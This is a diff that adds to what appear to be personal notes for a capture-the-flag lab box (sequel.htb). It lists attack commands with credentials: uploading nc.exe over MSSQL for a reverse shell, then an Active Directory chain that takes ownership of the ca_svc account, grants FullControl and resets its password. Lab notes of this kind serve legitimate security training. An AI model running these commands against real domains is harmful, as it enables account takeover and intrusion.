@@ -161,6 +161,18 @@ impacket-mssqlclient sequel.htb/'sa:MSSQLP@ssw0rd!'@10.129.232.128
 # Get reverse shell (https://www.hackingarticles.in/mssql-for-pentester-command-execution-with-xp_cmdshell/)
 apt install windows-binaries
 nxc mssql 10.129.232.128 -u 'sa' -p 'MSSQLP@ssw0rd!' --local-auth --put-file /usr/share/windows-resources/binaries/nc.exe c:\Users\Public\nc.exe
+```
 
+## AD Permissions exploit
+```
+# PERMISSIONS WriteOwner
+owneredit.py -new-owner ryan -target ca_svc -action write -dc-ip 10.129.232.128 'sequel.htb/ryan':'WqSZAF6CysDQbGb3'
+impacket-owneredit -new-owner ryan -target ca_svc -action write -dc-ip 10.129.232.128 'sequel.htb/ryan':'WqSZAF6CysDQbGb3'
+# Then add DACL to allow password reset
+dacledit.py -action 'write' -rights 'FullControl' -principal 'ryan' -target 'ca_svc' 'sequel.htb'/'ryan':'WqSZAF6CysDQbGb3' -dc-ip 10.129.232.128
+impacket-dacledit -action 'write' -rights 'FullControl' -principal 'ryan' -target 'ca_svc' 'sequel.htb'/'ryan':'WqSZAF6CysDQbGb3' -dc-ip 10.129.232.128
+# Then password reset
+impacket-changepasswd -altuser 'sequel.htb/ryan' -altpass 'WqSZAF6CysDQbGb3' -newpass 'ClemClem123*' -reset 'sequel.htb/ca_svc'@10.129.232.128
+changepasswd.py -altuser 'sequel.htb/ryan' -altpass 'WqSZAF6CysDQbGb3' -newpass 'ClemClem123*' -reset 'sequel.htb/ca_svc'@10.129.232.128
 
 ```
